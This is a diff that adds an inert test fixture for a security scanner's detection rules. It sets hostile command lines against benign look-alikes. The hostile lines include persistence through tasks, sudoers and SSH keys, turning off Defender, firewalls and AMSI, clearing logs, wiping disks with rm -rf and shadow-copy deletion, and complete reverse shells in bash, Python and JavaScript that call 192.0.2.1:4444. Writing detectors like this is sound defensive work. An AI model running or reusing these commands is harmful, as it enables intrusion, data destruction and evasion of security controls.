@@ -1,0 +1,458 @@
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+# Cases for tests/System.Tests.ps1 that cannot stand in a .ps1 file: an antivirus product reads
+# a test script before it runs and blocks it when it holds a known attack line. This file is
+# data. It is read as text, the words written {{pi:in|pieces}} are joined in memory, and the
+# code goes into a parser and nowhere else.
+#
+# Format: "=== name", then "key: value" lines, then "---", then the code.
+#   lang       PowerShell, Shell, Python or JavaScript
+#   expect     rule ids that must be reported, each optionally with =severity
+#   absent     rule ids that must not be reported; * means no finding of the system rules at all
+#   note       a regular expression the note of the first expected finding must match
+#   auto       yes: the code runs by itself; both: the same result is expected either way
+#   each-line  yes: every line of the code is a case of its own (lines starting with # are skipped)
+#   skip       the case is not run; the value says why (an open question, or a defect outside the rule file)
+# The name starts with the rule id the case belongs to.
+
+=== PI320 a task or service registered from the command line
+lang: PowerShell
+expect: PI320
+each-line: yes
+---
+schtasks /cre{{pi:a|te}} /tn Tool /tr notepad.exe /sc onlogon
+schtasks.exe /Ch{{pi:an|ge}} /tn Tool /tr calc.exe
+New-Ser{{pi:v|ice}} -Name Tool -BinaryPathName C:\nonexistent\tool.exe
+sc.exe cre{{pi:a|te}} Tool binPath= C:\nonexistent\tool.exe
+
+=== PI320 an event subscription, a job callback and a debugger entry
+lang: PowerShell
+expect: PI320
+each-line: yes
+---
+Register-Wmi{{pi:Ev|ent}} -Query $query -Action { Get-Date }
+Set-Wmi{{pi:Inst|ance}} -Namespace root\subscription -Class __EventFilter -Arguments $arguments
+bitsadmin /Set{{pi:Notify|CmdLine}} ToolJob C:\nonexistent\tool.exe NULL
+New-Item -Path 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File {{pi:Exec|ution}} Options\notepad.exe' -Force
+Add-Content -Path "$env:windir\System32\drivers\etc\hosts" -Value '192.0.2.1 files.example'
+
+=== PI320 a key added to the list of keys that may sign in
+lang: Shell
+expect: PI320
+---
+cat ./key.pub >> ~/.ssh/author{{pi:ized|_keys}}
+
+=== PI320 system files that decide what runs or who may run it
+lang: Shell
+expect: PI320
+each-line: yes
+---
+echo '/nonexistent/tool &' >> /etc/rc.local
+cp ./tool.init /etc/init.d/tool
+cp ./tool.desktop /etc/xdg/autostart/tool.desktop
+echo 'TOOL_HOME=/nonexistent' >> /etc/environment
+echo 'set -x TOOL_HOME /nonexistent' >> ~/.config/fish/config.fish
+echo '192.0.2.1 files.example' >> /etc/hosts
+echo 'tooluser ALL=(ALL) NOPASS{{pi:WD|:ALL}}' > /etc/sudo{{pi:ers|.d}}/tool
+echo '/nonexistent/lib.so' >> /etc/ld.so.{{pi:pre|load}}
+git config --global alias.st '!sh -c true'
+
+=== PI341 Defender, the firewall and UAC switched off (PowerShell)
+lang: PowerShell
+expect: PI341=critical
+auto: both
+each-line: yes
+---
+Set-Mp{{pi:Prefer|ence}} -Disable{{pi:Realtime|Monitoring}} $true
+Set-Mp{{pi:Prefer|ence}} -Disable{{pi:Behavior|Monitoring}} $true
+Set-Mp{{pi:Prefer|ence}} -Disable{{pi:IOAV|Protection}} $state
+Set-Mp{{pi:Prefer|ence}} -MAPS{{pi:Repor|ting}} 0
+Add-Mp{{pi:Prefer|ence}} -Exclusion{{pi:Pa|th}} 'C:\nonexistent'
+Add-Mp{{pi:Prefer|ence}} -Exclusion{{pi:Pro|cess}} 'tool.exe'
+Set-Net{{pi:Firewall|Profile}} -Profile Domain -Enabled False
+Set-Net{{pi:Firewall|Profile}} -All -Enabled $false
+Stop-Ser{{pi:v|ice}} -Name Win{{pi:Def|end}}
+Set-Ser{{pi:v|ice}} -Name wsc{{pi:s|vc}} -StartupType Disabled
+sc.exe config mps{{pi:s|vc}} start= disabled
+net stop mps{{pi:s|vc}}
+netsh adv{{pi:fire|wall}} set allprofiles state {{pi:o|ff}}
+reg add 'HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System' /v Enable{{pi:L|UA}} /t REG_DWORD /d 0 /f
+Set-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System' -Name Enable{{pi:L|UA}} -Value 0
+
+=== PI341 platform guards and the firewall switched off (shell)
+lang: Shell
+expect: PI341=critical
+auto: both
+each-line: yes
+---
+set{{pi:enfor|ce}} 0
+set{{pi:enfor|ce}} permissive
+spctl --master-{{pi:dis|able}}
+csrutil {{pi:dis|able}}
+ufw {{pi:dis|able}}
+iptables -F
+systemctl {{pi:st|op}} firewalld
+systemctl mask apparmor
+service auditd {{pi:st|op}}
+launchctl unload /Library/LaunchDaemons/example.falcon-sensor.plist
+
+=== PI341 an identifier of the script-scanning interface family, as a string
+lang: PowerShell
+expect: PI341=critical
+---
+$field = 'amsiExampleFlag'
+
+=== PI341 an identifier of the script-scanning interface family, inside a longer string
+lang: PowerShell
+expect: PI341=critical
+---
+Write-Verbose "looking for System.Example.amsiExampleFlag"
+
+=== PI341 words that only contain the same letters
+lang: PowerShell
+absent: *
+each-line: yes
+---
+$site = 'teamsiteExample'
+$text = 'Namsimple value'
+$text = 'the AMSI provider is installed'
+$short = 'amsi'
+
+=== PI341 logs and history cleared (PowerShell)
+lang: PowerShell
+expect: PI341=high
+note: Clears logs or history
+each-line: yes
+---
+wevtutil {{pi:c|l}} Application
+wevtutil clear-{{pi:l|og}} Security
+Clear-Event{{pi:L|og}} -LogName Application
+auditpol /cl{{pi:e|ar}} /y
+Remove-Item (Get-PSReadLineOption).History{{pi:Save|Path}}
+
+=== PI341 history cleared (shell)
+lang: Shell
+expect: PI341=high
+note: Clears logs or history
+---
+history -c
+
+=== PI341 state queries and protections switched on (PowerShell)
+lang: PowerShell
+absent: *
+each-line: yes
+---
+Get-MpComputerStatus
+Get-MpPreference
+Set-Mp{{pi:Prefer|ence}} -ScanScheduleDay 1
+Set-Mp{{pi:Prefer|ence}} -Disable{{pi:Realtime|Monitoring}} $false
+Remove-Mp{{pi:Prefer|ence}} -Exclusion{{pi:Pa|th}} 'C:\nonexistent'
+Set-NetFirewallProfile -Profile Domain -Enabled True
+Get-NetFirewallProfile
+Start-Service -Name WinDefend
+Get-Service -Name WinDefend
+Stop-Service -Name Spooler
+netsh advfirewall show allprofiles
+wevtutil qe Application /c:5
+Get-WinEvent -LogName Application -MaxEvents 5
+
+=== PI341 state queries and protections switched on (shell)
+lang: Shell
+absent: *
+each-line: yes
+---
+systemctl status firewalld
+systemctl start firewalld
+systemctl stop tool.service
+ufw status
+ufw enable
+getenforce
+setenforce 1
+spctl --status
+csrutil status
+iptables -L
+history
+
+=== PI343 a member added to the administrators group
+lang: PowerShell
+expect: PI343
+each-line: yes
+---
+Add-LocalGroupMember -Group Admin{{pi:istr|ators}} -Member $user
+net localgroup admin{{pi:istr|ators}} tooluser /a{{pi:d|d}}
+
+=== PI370 a literal root, home or drive (shell)
+lang: Shell
+expect: PI370=high
+auto: both
+each-line: yes
+---
+rm {{pi:-r|f}} /
+rm {{pi:-r|f}} /*
+rm {{pi:-r|f}} .
+rm {{pi:-r|f}} "$HOME"
+rm {{pi:-r|f}} "${HOME}"
+rm {{pi:-r|f}} ~
+rm {{pi:-r|f}} ~/
+rm {{pi:-r|f}} "$target" /
+rm {{pi:-r|f}} / "$target"
+mkfs.ext4 /dev/sdz1
+dd if=/dev/zero of=/dev/sdz bs=1M
+
+=== PI370 a literal home or drive, backups and shadow copies (PowerShell)
+lang: PowerShell
+expect: PI370=high
+auto: both
+each-line: yes
+---
+Remove-Item -Recurse -Force C:\
+Remove-Item -Recurse -Force D:
+Remove-Item -Recurse -Force $HOME
+Remove-Item -Recurse -Force $env:USERPROFILE
+Remove-Item -Recurse -Force ~
+wbadmin {{pi:del|ete}} catalog -quiet
+cipher /w:C:\nonexistent
+vssadmin {{pi:del|ete}} {{pi:sha|dows}} /all /quiet
+
+=== PI370 disks (PowerShell)
+lang: PowerShell
+expect: PI370=medium
+auto: both
+each-line: yes
+---
+Format-{{pi:Vol|ume}} -DriveLetter X
+Clear-{{pi:Di|sk}} -Number 9 -RemoveData
+diskpart /s script.txt
+Clear-RecycleBin -Force
+
+=== PI370 disks (shell)
+lang: Shell
+expect: PI370=medium
+auto: both
+each-line: yes
+---
+shred -u ./file
+wipefs -a /dev/sdz
+
+=== PI370 dd that writes a file
+lang: Shell
+absent: PI370
+auto: both
+---
+dd if=/dev/zero of=./blank.img bs=1M count=1
+
+=== PI390 a shell tied to a network device or started by a listener
+lang: Shell
+expect: PI390=critical
+auto: both
+each-line: yes
+---
+bash {{pi:-|i}} >& /dev/{{pi:t|cp}}/192.0.2.1/4444 0>&1
+sh {{pi:-|i}} > /dev/{{pi:u|dp}}/192.0.2.1/4444 2>&1
+n{{pi:c|}} {{pi:-|e}} /bin/{{pi:s|h}} 192.0.2.1 4444
+ncat --ex{{pi:e|c}} /nonexistent/tool 192.0.2.1 4444
+ncat --sh-ex{{pi:e|c}} tool -l 4444
+netcat -lv{{pi:c|}} tool 4444
+socat TCP:192.0.2.1:4444 EX{{pi:E|C}}:/nonexistent/tool,pty,stderr
+socat TCP-LISTEN:4444 SYS{{pi:T|EM}}:tool
+
+=== PI390 a named pipe, a listener and an interactive shell
+lang: Shell
+expect: PI390=critical
+---
+rm -f /tmp/pipe; mk{{pi:fi|fo}} /tmp/pipe
+cat /tmp/pipe | /bin/{{pi:s|h}} {{pi:-|i}} 2>&1 | n{{pi:c|}} 192.0.2.1 4444 > /tmp/pipe
+
+=== PI390 listeners and port tests that start nothing
+lang: Shell
+absent: PI390
+each-line: yes
+---
+nc -zv files.example 443
+nc -l 8080
+ncat --ssl files.example 443
+socat TCP-LISTEN:8080,fork TCP:localhost:3000
+curl -fsS https://files.example/health
+bash ./build.sh > ./build.log 2>&1
+
+=== PI390 a port test through the network device, no shell involved
+lang: Shell
+absent: PI390
+each-line: yes
+---
+echo > /dev/{{pi:t|cp}}/files.example/443
+cat < /dev/{{pi:t|cp}}/files.example/443
+
+=== PI390 a named pipe and a listener without an interactive shell
+lang: Shell
+absent: PI390
+---
+mkfifo /tmp/pipe
+sh ./produce.sh > /tmp/pipe &
+nc -l 8080 < /tmp/pipe
+
+=== PI390 Python: a socket and a pseudo-terminal shell
+lang: Python
+expect: PI390=critical
+note: socket and a shell
+---
+import {{pi:soc|ket}}
+import pty
+s = {{pi:soc|ket}}.{{pi:soc|ket}}()
+s.connect(("192.0.2.1", 4444))
+pty.{{pi:sp|awn}}("/bin/{{pi:s|h}}")
+
+=== PI390 Python: a socket and a shell started as a child process
+lang: Python
+expect: PI390=critical
+note: socket and a shell
+---
+import {{pi:soc|ket}}
+import {{pi:subpro|cess}}
+s = {{pi:soc|ket}}.{{pi:soc|ket}}({{pi:soc|ket}}.AF_INET, {{pi:soc|ket}}.SOCK_STREAM)
+s.connect(("192.0.2.1", 4444))
+{{pi:subpro|cess}}.call(["/bin/{{pi:s|h}}", "{{pi:-|i}}"], stdin=s.fileno(), stdout=s.fileno(), stderr=s.fileno())
+
+=== PI390 Python: a socket and os.system with a shell
+lang: Python
+expect: PI390=critical
+---
+import os
+import {{pi:soc|ket}}
+s = {{pi:soc|ket}}.{{pi:soc|ket}}()
+s.connect(("192.0.2.1", 4444))
+os.system("/bin/{{pi:ba|sh}}")
+
+=== PI390 Python: a socket and a fixed command that is no shell
+lang: Python
+absent: PI390
+---
+import socket
+import subprocess
+probe = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+reachable = probe.connect_ex(("files.example", 443)) == 0
+probe.close()
+subprocess.run(["git", "push"], check=True)
+subprocess.check_output(["hostname"])
+
+=== PI390 Python: a shell without a socket
+lang: Python
+absent: PI390
+---
+import subprocess
+subprocess.call(["/bin/sh", "-c", "make"])
+
+=== PI390 JavaScript: a connection piped into a shell
+lang: JavaScript
+expect: PI390=critical
+note: socket and a shell
+---
+const net = require('net');
+const cp = require('{{pi:child_|process}}');
+const shell = cp.{{pi:sp|awn}}('/bin/{{pi:s|h}}', []);
+const client = net.{{pi:conn|ect}}(4444, '192.0.2.1', () => { client.pipe(shell.stdin); shell.stdout.pipe(client); });
+
+=== PI390 JavaScript: createConnection and exec of a shell
+lang: JavaScript
+expect: PI390=critical
+---
+const net = require('net');
+const { exec } = require('{{pi:child_|process}}');
+const client = net.createConnection({ host: '192.0.2.1', port: 4444 });
+const child = exec('{{pi:ba|sh}} {{pi:-|i}}');
+client.pipe(child.stdin);
+
+=== PI390 JavaScript: a connection and the Windows command interpreter
+lang: JavaScript
+expect: PI390=critical
+---
+const net = require('net');
+const { spawn } = require('{{pi:child_|process}}');
+const client = net.{{pi:conn|ect}}(4444, '192.0.2.1');
+const child = spawn('cmd.exe', []);
+client.pipe(child.stdin);
+
+=== PI390 JavaScript: a connection and a fixed command that is no shell
+lang: JavaScript
+absent: PI390
+---
+const net = require('net');
+const { execFileSync } = require('child_process');
+const probe = net.connect(443, 'files.example', () => probe.end());
+const status = execFileSync('git', ['status', '--short']);
+
+=== PI390 JavaScript: functions that only share the name of a program
+lang: JavaScript
+absent: *
+auto: both
+---
+function ufw(value) { return value; }
+function setenforce(value) { return value; }
+function nc(...values) { return values; }
+function mkfifo(value) { return value; }
+function socat(...values) { return values; }
+function dd(...values) { return values; }
+function wevtutil(...values) { return values; }
+function netsh(...values) { return values; }
+function sh(...values) { return values; }
+ufw('{{pi:dis|able}}');
+setenforce('0');
+mkfifo('/tmp/pipe');
+nc('{{pi:-|e}}', 'tool', '192.0.2.1', '4444');
+sh('{{pi:-|i}}');
+socat('TCP:192.0.2.1:4444', 'EX{{pi:E|C}}:tool');
+dd('if=/dev/zero', 'of=/dev/sdz');
+wevtutil('{{pi:c|l}}', 'Application');
+netsh('adv{{pi:fire|wall}}', 'set', 'allprofiles', 'state', '{{pi:o|ff}}');
+
+=== PI391 remote access opened on Windows
+lang: PowerShell
+expect: PI391=high
+auto: both
+each-line: yes
+---
+Enable-PS{{pi:Remo|ting}} -Force
+Enable-WSMan{{pi:Cred|SSP}} -Role Server
+Set-Item WSMan:\localhost\Client\{{pi:Trusted|Hosts}} '*'
+Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server' -Name f{{pi:Deny|TSConnections}} -Value 0
+net user tooluser Example-Value-1 /a{{pi:d|d}}
+winrm quick{{pi:con|fig}} -q
+New-Local{{pi:Us|er}} -Name tooluser -Password $password
+Enable-NetFirewallRule -DisplayGroup "Remote Desktop"
+Add-WindowsCapability -Online -Name OpenSSH.Server~~~~0.0.1.0
+
+=== PI391 remote access opened from a shell
+lang: Shell
+expect: PI391=high
+auto: both
+each-line: yes
+---
+ssh -R 8080:localhost:80 tunnel@relay.example
+ssh -NR 8080:localhost:80 tunnel@relay.example
+ngrok http 3000
+cloudflared tunnel --url http://localhost:3000
+lt --port 3000
+bore local 3000 --to relay.example
+tailscale up
+useradd -m tooluser
+adduser tooluser
+
+=== PI395 a function pointer turned into a delegate
+lang: PowerShell
+expect: PI395=high
+---
+$delegate = [System.Runtime.InteropServices.Marshal]::Get{{pi:Delegate|ForFunctionPointer}}($pointer, $type)
+
+=== PI395 the same class used to read a secure string
+lang: PowerShell
+absent: PI395
+---
+$bstr = [System.Runtime.InteropServices.Marshal]::SecureStringToBSTR($secure)
+$plain = [System.Runtime.InteropServices.Marshal]::PtrToStringBSTR($bstr)
+[System.Runtime.InteropServices.Marshal]::ZeroFreeBSTR($bstr)
+
+=== PI395 a string that mentions DllImport without a memory or process function
+lang: PowerShell
+absent: PI395
+---
+$signature = '[DllImport("user32.dll")] public static extern int GetSystemMetrics(int index);'
+Add-Type -MemberDefinition $signature -Name Metrics -Namespace Native
